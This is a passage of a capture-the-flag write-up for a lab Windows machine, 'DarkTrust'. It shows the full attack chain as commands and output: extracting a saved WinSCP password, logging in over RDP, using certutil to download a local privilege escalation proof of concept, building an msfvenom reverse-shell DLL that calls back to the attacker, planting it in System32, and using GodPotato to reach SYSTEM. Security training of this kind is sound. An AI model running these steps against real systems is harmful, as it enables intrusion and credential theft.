+  │ BalloonNotifications=1
+  │ NotificationsTimeout=10
+  │ NotificationsStickTime=2
+  │ CopyParamAutoSelectNotice=1
+  │ LockToolbars=0
+  │ SelectiveToolbarText=1
+  │ LargerToolbar=1
+  │ AutoOpenInPutty=0
+  │ RefreshRemotePanel=0
+  │ RefreshRemotePanelInterval=176CC1166CC1463F
+  │ PanelFontName=
+  │ PanelFontSize=0
+  │ PanelFontStyle=0
+  │ PanelFontCharset=1
+  │ NaturalOrderNumericalSorting=1
+  │ AlwaysSortDirectoriesByName=0
+  │ FullRowSelect=0
+  │ OfferedEditorAutoConfig=0
+  │ LastMonitor=0
+  │ VersionHistory=607010000,stable
+  │ EnableQueueByDefault=1
+  │ OpenedStoredSessionFolders=
+  │ AutoImportedFromPuttyOrFilezilla=0
+  │ GenerateUrlComponents=-1
+  │ GenerateUrlCodeTarget=0
+  │ GenerateUrlScriptFormat=0
+  │ GenerateUrlAssemblyLanguage=0
+  │ ExternalSessionInExistingInstance=1
+  │ ShowLoginWhenNoSession=1
+  │ KeepLoginAfterOpenInPutty=0
+  │ KeepOpenWhenNoSession=1
+  │ DefaultToNewRemoteTab=1
+  │ LocalIconsByExt=0
+  │ FlashTaskbar=1
+  │ MaxSessions=100
+  │ BidiModeOverride=0
+  │ FlipChildrenOverride=0
+  │ ShowTips=1
+  │ TipsSeen=
+  │ TipsShown=D75B8EE8A9A3E640
+  │ FileColors=
+  │ RunsSinceLastTip=1
+  │ HonorDrivePolicy=1
+  │ UseABDrives=1
+  │ LastMachineInstallations=0
+  │ ExtensionsDeleted=
+  │ ExtensionsOrder=
+  │ ExtensionsShortCuts=
+  │ TimeoutShellOperations=1
+  │ TimeoutShellIconRetrieval=0
+  │ UseIconUpdateThread=1
+  │ AllowWindowPrint=0
+  │ StoreTransition=1
+  │ QueueTransferLimitMax=9
+  │ HiContrast=0
+  │ EditorCheckNotModified=0
+  │ SessionTabCaptionTruncation=1
+  │ LoadingTooLongLimit=15
+  │ RemoteThumbnailMask=
+  │ RemoteThumbnailSizeLimit=51200
+  │ FirstRun=2026-12-09
+  │ 
+  │ [Configuration\Logging]
+  │ Logging=0
+  │ LogFileName=%25TEMP%25%5C!S.log
+  │ LogFileAppend=1
+  │ LogSensitive=0
+  │ LogMaxSize=0
+  │ LogMaxCount=0
+  │ LogProtocol=0
+  │ LogActions=0
+  │ ActionsLogFileName=%25TEMP%25%5C!S.xml
+  │ 
+  │ [Configuration\Interface\CopyParam]
+  │ AddXToDirectories=1
+  │ Masks=*.*html;%20*.htm;%20*.txt;%20*.php;%20*.php3;%20*.cgi;%20*.c;%20*.cpp;%20*.h;%20*.pas;%20*.bas;%20*.tex;%20*.pl;%20*.js;%20.htaccess;%20*.xtml;%20*.css;%20*.cfg;%20*.ini;%20*.sh;%20*.xml
+  │ FileNameCase=0
+  │ PreserveReadOnly=0
+  │ PreserveTime=1
+  │ PreserveTimeDirs=0
+  │ PreserveRights=0
+  │ IgnorePermErrors=0
+  │ Text=rw-r--r--
+  │ TransferMode=0
+  │ ResumeSupport=1
+  │ ResumeThreshold=102400
+  │ ReplaceInvalidChars=1
+  │ LocalInvalidChars=/%5C:*%3F&quot;&lt;&gt;|
+  │ CalculateSize=1
+  │ IncludeFileMask=
+  │ ClearArchive=0
+  │ RemoveCtrlZ=0
+  │ RemoveBOM=0
+  │ CPSLimit=0
+  │ NewerOnly=0
+  │ EncryptNewFiles=1
+  │ ExcludeHiddenFiles=0
+  │ ExcludeEmptyDirectories=0
+  │ Queue=0
+  │ QueueNoConfirmation=1
+  │ QueueParallel=1
+  │ CopyParamList=-1
+  │ 
+  │ [Configuration\Interface\NewDirectory2]
+  │ Valid=00
+  │ 
+  │ [Configuration\Interface\SynchronizeChecklist]
+  │ WindowParams=0;-1;-1;1090;700;0;96
+  │ ListParams=1;1|150,1;100,1;80,1;130,1;25,1;100,1;80,1;130,1;@96|0;1;2;3;4;5;6;7
+  │ 
+  │ [Configuration\Interface\FindFile]
+  │ WindowParams=646,481,96
+  │ ListParams=1;1|125,1;181,1;80,1;122,1;@96|0;1;2;3|/1
+  │ 
+  │ [Configuration\Interface\ConsoleWin]
+  │ WindowSize=570,430,96
+  │ 
+  │ [Configuration\Interface\LoginDialog]
+  │ WindowSize=660,430,96
+  │ SiteSearch=1
+  │ 
+  │ [Configuration\Interface\Editor]
+  │ FontName2=Consolas
+  │ FontSize=11
+  │ FontStyle=0
+  │ FontCharset=1
+  │ FontColor=0
+  │ BackgroundColor=0
+  │ WordWrap=0
+  │ FindText=
+  │ ReplaceText=
+  │ FindMatchCase=0
+  │ FindWholeWord=0
+  │ FindDown=1
+  │ TabSize=8
+  │ MaxEditors=500
+  │ EarlyClose=2
+  │ SDIShellEditor=0
+  │ WindowParams=
+  │ Encoding=65001
+  │ WarnOnEncodingFallback=1
+  │ WarnOrLargeFileSize=1
+  │ LargeFileSize=10240
+  │ AutoFont=1
+  │ DisableSmoothScroll=0
+  │ 
+  │ [Configuration\Interface\QueueView]
+  │ Height=140
+  │ HeightPixelsPerInch=96
+  │ Layout=70,250,250,80,80,80,100,;96
+  │ Show=1
+  │ LastHideShow=1
+  │ ToolBar=1
+  │ Label=1
+  │ FileList=0
+  │ FileListHeight=90
+  │ FileListHeightPixelsPerInch=96
+  │ 
+  │ [Configuration\Interface\Updates]
+  │ Period=0
+  │ LastCheck=000000000000F03F
+  │ HaveResults=0
+  │ ShownResults=0
+  │ BetaVersions=2
+  │ ShowOnStartup=1
+  │ AuthenticationEmail=
+  │ Mode=
+  │ ConnectionType=1
+  │ ProxyHost=
+  │ ProxyPort=8080
+  │ ForVersion=0
+  │ Version=0
+  │ Message=
+  │ Critical=0
+  │ Release=
+  │ Disabled=0
+  │ Url=
+  │ UrlButton=
+  │ NewsUrl=
+  │ NewsWidth=0
+  │ NewsHeight=0
+  │ DownloadUrl=
+  │ DownloadSize=0
+  │ DownloadSha256=
+  │ AuthenticationError=
+  │ OpenGettingStarted=0
+  │ DownloadingUrl=
+  │ TipsWidth=0
+  │ TipsHeight=0
+  │ TipsUrl=
+  │ Tips=
+  │ TipsIntervalDays=7
+  │ TipsIntervalRuns=5
+  │ DotNetVersion=
+  │ ConsoleVersion=
+  │ 
+  │ [Configuration\Interface\Explorer]
+  │ ToolbarsLayout2=Queue=1::0+-1,Menu=1:TopDock:0+0,Buttons=1:TopDock:2+0,Selection=0:TopDock:3+0,Session=0:TopDock:6+0,Preferences=1:TopDock:4+0,Sort=0:TopDock:5+0,Address=1:TopDock:1+0,Updates=1:TopDock:4+393,Transfer=1:TopDock:4+171,CustomCommands=0:TopDock:7+0,PixelsPerInch=96
+  │ ToolbarsButtons=
+  │ DirViewParams=0;1;0|150,1;70,1;150,1;79,1;62,1;55,0;20,0;150,0;125,0;@96|6;7;8;0;1;2;3;4;5
+  │ LastLocalTargetDirectory=C:%5CUsers%5CAdministrator%5CDocuments
+  │ SessionsTabs=1
+  │ StatusBar=1
+  │ WindowParams=-1;-1;960;720;0;96
+  │ ViewStyle=0
+  │ ShowFullAddress=1
+  │ DriveView=1
+  │ DriveViewWidth=180
+  │ DriveViewWidthPixelsPerInch=96
+  │ 
+  │ [Configuration\Interface\Commander]
+  │ ToolbarsLayout2=Queue=1::0+-1,Menu=1:TopDock:0+0,Preferences=1:TopDock:1+228,Session=0:TopDock:1+602,Sort=0:TopDock:2+0,Commands=1:TopDock:1+0,Updates=1:TopDock:1+596,Transfer=1:TopDock:1+341,CustomCommands=0:TopDock:3+0,RemoteHistory=1:RemoteTopDock:0+172,RemoteNavigation=1:RemoteTopDock:0+252,RemotePath=1:RemoteTopDock:0+0,RemoteFile=1:RemoteTopDock:1+0,RemoteSelection=1:RemoteTopDock:1+345,LocalHistory=1:LocalTopDock:0+207,LocalNavigation=1:LocalTopDock:0+287,LocalPath=1:LocalTopDock:0+0,LocalFile=1:LocalTopDock:1+0,LocalSelection=1:LocalTopDock:1+329,Toolbar2=0:BottomDock:1+0,CommandLine=0:BottomDock:0+0,PixelsPerInch=96
+  │ ToolbarsButtons=Reconnect=ReconnectSession:0
+  │ CurrentPanel=0
+  │ LocalPanelWidth=000000000000E03F
+  │ SwappedPanels=0
+  │ SessionsTabs=1
+  │ StatusBar=1
+  │ WindowParams=104;104;1194;804;0;96
+  │ ExplorerStyleSelection=2
+  │ PreserveLocalDirectory=0
+  │ CompareByTime=1
+  │ CompareBySize=0
+  │ TreeOnLeft=0
+  │ ExplorerKeyboardShortcuts=0
+  │ SystemContextMenu=0
+  │ 
+  │ [Configuration\Interface\Commander\LocalPanel]
+  │ DirViewParams=0;1|150,1;70,1;120,1;150,1;55,0;55,0;@96|5;4;0;1;2;3
+  │ ViewStyle=3
+  │ StatusBar=1
+  │ DriveView=0
+  │ DriveViewHeight=100
+  │ DriveViewHeightPixelsPerInch=96
+  │ DriveViewWidth=100
+  │ DriveViewWidthPixelsPerInch=96
+  │ LastPath=C:%5CUsers%5CAdministrator%5CDocuments
+  │ 
+  │ [Configuration\Interface\Commander\RemotePanel]
+  │ DirViewParams=0;1|150,1;70,1;150,1;79,1;62,1;55,0;20,0;150,0;125,0;@96|6;7;8;5;0;1;2;3;4
+  │ ViewStyle=3
+  │ StatusBar=1
+  │ DriveView=0
+  │ DriveViewHeight=100
+  │ DriveViewHeightPixelsPerInch=96
+  │ DriveViewWidth=100
+  │ DriveViewWidthPixelsPerInch=96
+  │ LastPath=
+  │ 
+  │ [Configuration\Interface\Commander\OtherLocalPanel]
+  │ DirViewParams=0;1|150,1;70,1;120,1;150,1;55,0;55,0;@96|5;4;0;1;2;3
+  │ ViewStyle=3
+  │ LastPath=C:%5CUsers%5CAdministrator%5CDocuments
+  │ 
+  │ [Configuration\Security]
+  │ UseMasterPassword=0
+  │ MasterPasswordVerifier=
+  │ 
+  │ [Configuration\Interface\Editor\0]
+  │ FileMask=*.*
+  │ Editor=0
+  │ ExternalEditor=
+  │ ExternalEditorText=0
+  │ SDIExternalEditor=1
+  │ DetectMDIExternalEditor=0
+  │ 
+  │ [Configuration\Interface\Editor\1]
+  │ FileMask=*.*
+  │ Editor=1
+  │ ExternalEditor=notepad.exe
+  │ ExternalEditorText=0
+  │ SDIExternalEditor=1
+  │ DetectMDIExternalEditor=0
+  ├─ stderr:
+  │  
+  ORPHEUS CMD&gt; dir C:\Users\svc_web\AppData\Roaming\WinSCP*
+  ├─ Output path: %TEMP%\
+  │  Volume in drive C has no label.
+  │  Volume Serial Number is 8406-6C33
+  │ 
+  │  Directory of C:\Users\svc_web\AppData\Roaming
+  ├─ stderr:
+  │  
+  │ File Not Found
+  ORPHEUS CMD&gt;</code></pre>
+<p>The collected WinSCP configuration contains a saved session for user <code>sarah</code> on <code>dc.darktrust.htb</code> and an encrypted password field. The settings show <code>UseMasterPassword=0</code>, so the extractor can decode the saved password without a separate master password. The later extractor output confirms the result.</p>
+<pre><code>│ File Not Found
+  ORPHEUS CMD&gt; type C:\Users\svc_web\Desktop\user.txt
+  ├─ Output path: %TEMP%\
+  │ c6697ee906f8952ba4d4467a44dad400
+  ├─ stderr:
+  │</code></pre>
+<p>The first path checked for <code>user.txt</code> was wrong, but the next command reads the flag from <code>svc_web</code>’s desktop. The 32 character value is the user flag. This confirms the web command execution context can read that account’s flag.</p>
+<pre><code>root in WinSCPPasswdExtractor on  master [!] is 📦 v1.3.0 via 🐍 v3.14.10 (venv) 
+❯ cd /home/yoinkas/HACKER/TOOLS/WinSCPPasswdExtractor
+source venv/bin/activate
+python3 winscppasswdextractor/WinSCPPasswdExtractor.py --path /home/yoinkas/HTB/MAChines/DarkTrust/WinSCP.ini 
+
+ __          ___        _____  _____ _____  _____                          _ ______      _                  _             
+ \ \        / (_)      / ____|/ ____|  __ \|  __ \                        | |  ____|    | |                | |            
+  \ \  /\  / / _ _ __ | (___ | |    | |__) | |__) |_ _ ___ _____      ____| | |__  __  _| |_ _ __ __ _  ___| |_ ___  _ __ 
+   \ \/  \/ / | | &#39;_ \ \___ \| |    |  ___/|  ___/ _` / __/ __\ \ /\ / / _` |  __| \ \/ / __| &#39;__/ _` |/ __| __/ _ \| &#39;__|
+    \  /\  /  | | | | |____) | |____| |    | |  | (_| \__ \__ \\ V  V / (_| | |____ &gt;  &lt;| |_| | | (_| | (__| || (_) | |   
+     \/  \/   |_|_| |_|_____/ \_____|_|    |_|   \__,_|___/___/ \_/\_/ \__,_|______/_/\_\\__|_|  \__,_|\___|\__\___/|_|   
+                                                                                                                                                                                                                                                                                           
+                        Extract WinSCP Credentials from any Windows System or winscp config file
+                                                    Made by NeffIsBack
+                                                      Version: 1.3.0
+
+Looking for WinSCP creds in /home/yoinkas/HTB/MAChines/DarkTrust/WinSCP.ini...
+WinSCP.ini file found in /home/yoinkas/HTB/MAChines/DarkTrust/WinSCP.ini. Extracting Credentials...
+[=======WinSCP.ini=======]
+=====Sessions\sarah@dc.darktrust.htb=====
+HostName: dc.darktrust.htb
+PortNumber: NO_PORT_FOUND
+UserName: sarah
+Password: eHZGymcLkQnN7!
+PublicKeyFile: NO_PUBLIC_KEY</code></pre>
+<p>The extractor parses the copied WinSCP.ini and recovers Sarah’s saved password. This turns the configuration disclosure into an interactive credential that can be tested against the exposed RDP service.</p>
+<pre><code>root in WinSCPPasswdExtractor on  master [!] is 📦 v1.3.0 via 🐍 v3.14.10 (venv) took 3s 
+❯ xfreerdp /v:10.129.204.113 /u:sarah /p:&#39;eHZGymcLkQnN7!&#39; /cert:ignore /dynamic-resolution</code></pre>
+<p>FreeRDP connects to the target over RDP as Sarah using the recovered password. <code>/cert:ignore</code> accepts the lab’s untrusted certificate, and <code>/dynamic-resolution</code> adjusts the remote desktop size. The next steps show Sarah’s limited, non administrator session.</p>
+<figure><img src="assets/image-b-mxqh6lwd-is6cfv.png" alt="SConfig shows Sarah is not an administrator; the warning explains why the local administrator option is denied." /><figcaption>SConfig shows Sarah is not an administrator; the warning explains why the local administrator option is denied.</figcaption></figure>
+<p>This screenshot shows the Windows Server SConfig menu and explicitly warns that Sarah’s session is not running as an administrator. That explains why adding a local administrator from SConfig is denied. Choose the command line option to continue in Sarah’s existing shell, then use the group check above to confirm her token.</p>
+<p>press 7 and then 3 and add sarah you get access denied because</p>
+<p><span class="" style="color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;">you're in </span><span style="font-weight: 600; color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;"><span class="" style="scroll-behavior: auto !important;">SConfig</span></span><span class="" style="color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;">, and the banner says </span><em style="color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;"><span class="" style="scroll-behavior: auto !important;">"This session isn't running as an administrator, so functionality is limited."</span></em><span class="" style="color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;"> That's why option 3 ("Add local administrator") failed — SConfig itself needs elevation, and </span><code style="font-variant-numeric: normal; font-variant-east-asian: normal; font-variant-alternates: normal; font-variant-position: normal; font-variant-emoji: normal; font-stretch: 100%; line-height: 22px; font-optical-sizing: auto; font-size-adjust: none; font-kerning: auto; font-feature-settings: normal; font-variation-settings: normal; font-family: Menlo, Monaco, Consolas, &quot;Cascadia Mono&quot;, &quot;Ubuntu Mono&quot;, &quot;DejaVu Sans Mono&quot;, &quot;Liberation Mono&quot;, &quot;JetBrains Mono&quot;, &quot;Fira Code&quot;, Cousine, &quot;Roboto Mono&quot;, &quot;Courier New&quot;, Courier, sans-serif, system-ui; background-color: rgb(44, 44, 46); border-radius: 6px; align-items: center; padding-top: 0px; padding-bottom: 0px; display: inline-flex; color: rgb(249, 250, 251); scroll-behavior: auto !important; font-size: 0.875em !important;">sarah</code><span class="" style="color: rgb(249, 250, 251); font-family: quote-cjk-patch, Inter, system-ui, -apple-system, BlinkMacSystemFont, &quot;Segoe UI&quot;, Roboto, Oxygen, Ubuntu, Cantarell, &quot;Open Sans&quot;, &quot;Helvetica Neue&quot;, sans-serif; font-size: 16px; background-color: rgb(21, 21, 23); scroll-behavior: auto !important;"> is not a local admin on this box.</span></p>
+<p>so now you enter 15 to get to the command line&nbsp;</p>
+<pre><code>PS C:\Users\sarah&gt; whoami /groups | findstr /i &quot;INTERACTIVE&quot;
+NT AUTHORITY\REMOTE INTERACTIVE LOGON  Well-known group S-1-5-14     Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\INTERACTIVE               Well-known group S-1-5-4      Mandatory group, Enabled by default, Enabled group
+PS C:\Users\sarah&gt;</code></pre>
+<p>This command filters Sarah’s group list for interactive logon groups. Both <code>REMOTE INTERACTIVE LOGON</code> and <code>INTERACTIVE</code> are present, which matters because the later CBS proof of concept specifically checks for an INTERACTIVE token. These groups do not mean Sarah is an administrator.</p>
+<p>starting a listener and transfer that file we need&nbsp;</p>
+<figure><img src="assets/image-b-mxqhhz2m-v8t3wg.png" alt="The terminal screenshot shows the failed command entry, the corrected group check, and the successful file transfer to Sarah’s desktop." /><figcaption>The terminal screenshot shows the failed command entry, the corrected group check, and the successful file transfer to Sarah’s desktop.</figcaption></figure>
+<p>This screenshot records the transition into Sarah’s shell. The first <code>whoami</code> attempt has a syntax error; the corrected command lists the interactive groups. The lower command then downloads the proof of concept to Sarah’s desktop, matching the next code block.</p>
+<pre><code>PS C:\Users\sarah&gt; cd C:\Users\sarah\Desktop
+&gt;&gt; certutil -urlcache -split -f http://10.10.14.185:8000/daedalus_cbs.exe .\daedalus_cbs.exe
+****  Online  ****
+  0000  ...
+  e800
+CertUtil: -URLCache command completed successfully.
+PS C:\Users\sarah\Desktop&gt; .\daedalus_cbs.exe check
+
+
+
+
+             CVE-2026-88235 | TRUSTEDINSTALLER PRIMITIVE
+
+  INTERACTIVE token:                         yes
+  CoInitializeEx                               0x00000000
+  CoInitializeSecurity                         0x00000000
+  CoCreateInstance(ICbsSession9)               0x00000000
+  ICbsSession9::Initialize                     0x00000000
+  CreateExternalTransformerExecutor            0x00000000
+  [VULNERABLE] Low-privilege INTERACTIVE caller obtained the privileged executor.</code></pre>
+<p>CertUtil downloads the CBS proof of concept to Sarah’s desktop, then its <code>check</code> mode probes the Component Based Servicing interfaces. The output reports that this low privilege INTERACTIVE caller obtained a privileged executor, identifying the local privilege escalation path used next.</p>
+<pre><code>root in /home/yoinkas 
+❯ mkdir -p /home/yoinkas/HACKER/TOOLS/trustfall &amp;&amp; cd /home/yoinkas/HACKER/TOOLS/trustfall
+
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.185 LPORT=9001 -f dll -o tzres.dll
+
+python3 -m http.server 8000
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Final size of dll file: 9216 bytes
+Saved as: tzres.dll
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...</code></pre>
+<p>This creates a working folder, builds a Windows x64 reverse shell DLL that calls back to the Linux host on port 9001, and starts a temporary HTTP server on port 8000 to transfer files. The generated DLL is named <code>tzres.dll</code> for the later file placement step.</p>
+<pre><code>yoinkas in ~ λ nc -lvnp 9001
+listening on [any] 9001 ...</code></pre>
+<p>Netcat listens on TCP port 9001 for the reverse shell. It must be listening before the target loads the DLL, or the callback will fail.</p>
+<pre><code>&gt; certutil -urlcache -split -f http://10.10.14.185:8000/tzres.dll C:\Users\sarah\Desktop\tzres.dll
+****  Online  ****
+  0000  ...
+  2400
+CertUtil: -URLCache command completed successfully.
+PS C:\Users\sarah\Desktop&gt; .\daedalus_cbs.exe copy --type File --src &quot;C:\Users\sarah\Desktop\tzres.dll&quot; --dst &quot;C:\Windows\System32\wbem\tzres.dll&quot;
+
+
+
+
+
+
+
+             CVE-2026-88235 | TRUSTEDINSTALLER PRIMITIVE
+
+  operation:   copy
+  type:        File
+  src:         C:\Users\sarah\Desktop\tzres.dll
+  dst:         C:\Windows\System32\wbem
+  name:        tzres.dll
+  run-root:    C:\Users\sarah\Desktop\poc-1420-7428734
+  file-storage: C:\Users\sarah\Desktop\poc-1420-7428734\pseudo
+  manifest:    C:\Users\sarah\Desktop\poc-1420-7428734\manifest.xml
+  template:    C:\Users\Default\NTUSER.DAT (65536 bytes)
+  ref-image:   C:\Users\sarah\Desktop\poc-1420-7428734\poc-ref
+  CoInitializeEx                               0x00000000
+  CoInitializeSecurity                         0x00000000
+  CoCreateInstance(ICbsSession9)               0x00000000
+  ICbsSession9::Initialize                     0x00000000
+  CreateExternalTransformerExecutor            0x00000000
+  Executor::Initialize                         0x00000000
+  Executor::Install                            0x00000000
+  Executor::Commit                             0x00000000
+  [*] COPY DATA SUCCESS
+  target-exists: yes
+PS C:\Users\sarah\Desktop&gt; systeminfo | Out-Null
+Loading TimeZone Information ...ERROR: The remote procedure call failed.
+PS C:\Users\sarah\Desktop&gt;</code></pre>
+<p>CertUtil transfers the DLL to Sarah’s desktop, then the CBS proof of concept copies it into the protected <code>wbem</code> directory using its privileged executor. The success message proves the file was placed. The following <code>systeminfo</code> command returns an RPC error, so this block does not show that the DLL was loaded; the successful callback is evidenced later.</p>
+<pre><code>root in HACKER/TOOLS/trustfall 
+❯ cd /home/yoinkas/HACKER/TOOLS/trustfall
+wget -q https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe -O GodPotato.exe
+                                                                                                                    
+
+root in HACKER/TOOLS/trustfall 
+❯ python3 -m http.server 8000 
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.129.204.113 - - [16/Dec/2026 14:18:28] &quot;GET /GodPotato.exe HTTP/1.1&quot; 200 -
+10.129.204.113 - - [16/Dec/2026 14:18:28] &quot;GET /GodPotato.exe HTTP/1.1&quot; 200 -</code></pre>
+<p>This downloads GodPotato for the final token impersonation step and serves it over HTTP. The two GET entries show that the target requested the file. They do not demonstrate execution yet; the resulting SYSTEM session appears in block 29.</p>
+<pre><code>yoinkas in ~ λ nc -lvnp 9001
+listening on [any] 9001 ...
+connect to [10.10.14.185] from (UNKNOWN) [10.129.204.113] 54636
+Microsoft Windows [Version 10.0.26100.33296]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Windows\System32&gt;type C:\Users\Public\root.txt
+type C:\Users\Public\root.txt
+The system cannot find the file specified.
+
+C:\Windows\System32&gt;certutil -urlcache -split -f http://10.10.14.185:8000/GodPotato.exe C:\Users\Public\gp.exe
+certutil -urlcache -split -f http://10.10.14.185:8000/GodPotato.exe C:\Users\Public\gp.exe
+****  Online  ****
+CertUtil: -URLCache command FAILED: 0x80072ee4 (WinHttp: 12004 ERROR_WINHTTP_INTERNAL_ERROR)
+CertUtil: An internal error occurred in the Microsoft Windows HTTP Services
+
+C:\Windows\System32&gt;certutil -urlcache -split -f http://10.10.14.185:8000/GodPotato.exe C:\Users\Public\gp.exe
+certutil -urlcache -split -f http://10.10.14.185:8000/GodPotato.exe C:\Users\Public\gp.exe
+****  Online  ****
+  0000  ...
+  e000
+CertUtil: -URLCache command completed successfully.
+
+C:\Windows\System32&gt;C:\Users\Public\gp.exe -cmd &quot;cmd /c type C:\Users\Administrator\Desktop\root.txt &gt; C:\Users\Public\root.txt&quot;
+C:\Users\Public\gp.exe -cmd &quot;cmd /c type C:\Users\Administrator\Desktop\root.txt &gt; C:\Users\Public\root.txt&quot;
+[*] CombaseModule: 0x140731079065600
+[*] DispatchTable: 0x140731081799248
+[*] UseProtseqFunction: 0x140731080771248
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] Trigger RPCSS
+[*] CreateNamedPipe \\.\pipe\9c91819b-e2f9-4a71-a0e7-334e9592eb5b\pipe\epmapper
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 0000b002-1004-ffff-d957-e677a00dff39
+[*] DCOM obj OXID: 0x81c0bad356dc33f1
+[*] DCOM obj OID: 0x88cfc96023222ba7
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Impersonation
+[*] Start Search System Token
+[*] PID : 432 Token:0x240  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation
+[*] Find System Token : True
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\SYSTEM
+[*] process start with pid 1536
+
+C:\Windows\System32&gt;type C:\Users\Public\root.txt
+type C:\Users\Public\root.txt
+f7358fac2dd980e81d317c108fc37af0</code></pre>
+<p>The listener receives a shell from DarkTrust. The first attempt checks the wrong root flag path; after GodPotato obtains a SYSTEM token, the command reads the flag from the Administrator desktop and writes it to a public path. The final output is the root flag and confirms the escalation chain succeeded.</p>
+
+</article></section></main><footer class="site-footer"><div class="container"><p>Yoinked by Yoinkas | Security writeups</p></div></footer></body></html>
